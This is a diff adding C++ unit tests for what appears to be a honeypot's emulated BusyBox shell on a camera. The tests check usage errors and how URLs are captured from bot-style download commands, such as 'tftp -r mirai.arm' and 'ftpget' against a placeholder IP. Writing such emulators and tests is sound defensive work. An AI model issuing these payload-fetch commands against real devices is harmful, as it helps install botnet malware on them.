@@ -103,6 +103,65 @@ TEST(BusyboxShell, FtpgetCredentialsAreNotTheHost) {
     EXPECT_EQ(shell.execute("ls b2.arm").status, 0);
 }
 
+// The applet wrapper's own refusals: a missing operand, an option the
+// applet does not take, an option with no value, --help, and an unknown
+// long option all answer in BusyBox's words, with its usage and status.
+TEST(BusyboxShell, AppletArgumentErrorsAreBusyboxsOwn) {
+    Shell shell = make_shell();
+    const auto tftp_bare = shell.execute("tftp");
+    EXPECT_EQ(1, tftp_bare.status);
+    EXPECT_TRUE(tftp_bare.output.starts_with("BusyBox v1.19.4")) << tftp_bare.output;
+    EXPECT_NE(tftp_bare.output.find("Usage: tftp [OPTIONS] HOST [PORT]"), std::string::npos);
+    const auto tftp_bad = shell.execute("tftp -z 203.0.113.9");
+    EXPECT_EQ(1, tftp_bad.status);
+    EXPECT_NE(tftp_bad.output.find("tftp: invalid option -- 'z'"), std::string::npos);
+    const auto ftp_short = shell.execute("ftpget 203.0.113.9");
+    EXPECT_EQ(1, ftp_short.status);
+    EXPECT_NE(ftp_short.output.find("Usage: ftpget [OPTIONS] HOST [LOCAL_FILE] REMOTE_FILE"),
+              std::string::npos);
+    const auto ftp_port = shell.execute("ftpget -P");
+    EXPECT_EQ(1, ftp_port.status);
+    EXPECT_NE(ftp_port.output.find("ftpget: option requires an argument -- 'P'"),
+              std::string::npos);
+    // --help shows the usage and fails, as BusyBox 1.19 does.
+    const auto help = shell.execute("ls --help");
+    EXPECT_EQ(1, help.status);
+    EXPECT_NE(help.output.find("Usage: ls "), std::string::npos);
+    const auto wget_bad = shell.execute("wget --no-such-option http://203.0.113.9/x");
+    EXPECT_EQ(1, wget_bad.status);
+    EXPECT_NE(wget_bad.output.find("wget: unrecognized option '--no-such-option'"),
+              std::string::npos);
+    // grep with no pattern is usage, status 2 even in BusyBox.
+    EXPECT_EQ(2, shell.execute("grep").status);
+    // rm -f with nothing to remove is quiet, as with a glob that matched
+    // nothing.
+    const auto rm = shell.execute("rm -f");
+    EXPECT_EQ("", rm.output);
+    EXPECT_EQ(0, rm.status);
+}
+
+// tftp and ftpget with nothing to fetch stay silent: no URL, no file, no
+// error. A missing host is not a failed download.
+TEST(BusyboxShell, DownloadersWithNothingToFetchStaySilent) {
+    Shell shell = make_shell();
+    EXPECT_TRUE(shell.execute("tftp -g").urls.empty());
+    EXPECT_TRUE(shell.execute("tftp -r mirai.arm").urls.empty());
+    EXPECT_TRUE(shell.execute("tftp -l x.bin -g 203.0.113.9").urls.empty());
+    EXPECT_TRUE(shell.execute("ftpget 203.0.113.9").urls.empty());
+    EXPECT_TRUE(shell.execute("ftpget").urls.empty());
+    // -b takes a block size, not a host: the URL still names the server.
+    const auto sized = shell.execute("tftp -b 512 -r f.bin -g 203.0.113.9");
+    ASSERT_EQ(sized.urls.size(), 1U);
+    EXPECT_EQ(sized.urls.front(), "tftp://203.0.113.9/f.bin");
+    // -P takes the port, not a file: the URL still names host and file.
+    // The download lands in the session's directory, so this runs in /tmp:
+    // the camera's root is read only.
+    const auto ported = shell.execute("cd /tmp; ftpget -P 2121 203.0.113.9 got /pub/got.arm");
+    ASSERT_EQ(ported.urls.size(), 1U);
+    EXPECT_EQ(ported.urls.front(), "ftp://203.0.113.9//pub/got.arm");
+    EXPECT_EQ(shell.execute("ls got").status, 0);
+}
+
 TEST(BusyboxShell, MenuWordsAreNotFound) {
     Shell shell = make_shell();
     // A bot sends these to leave a router's menu. The camera has no menu and
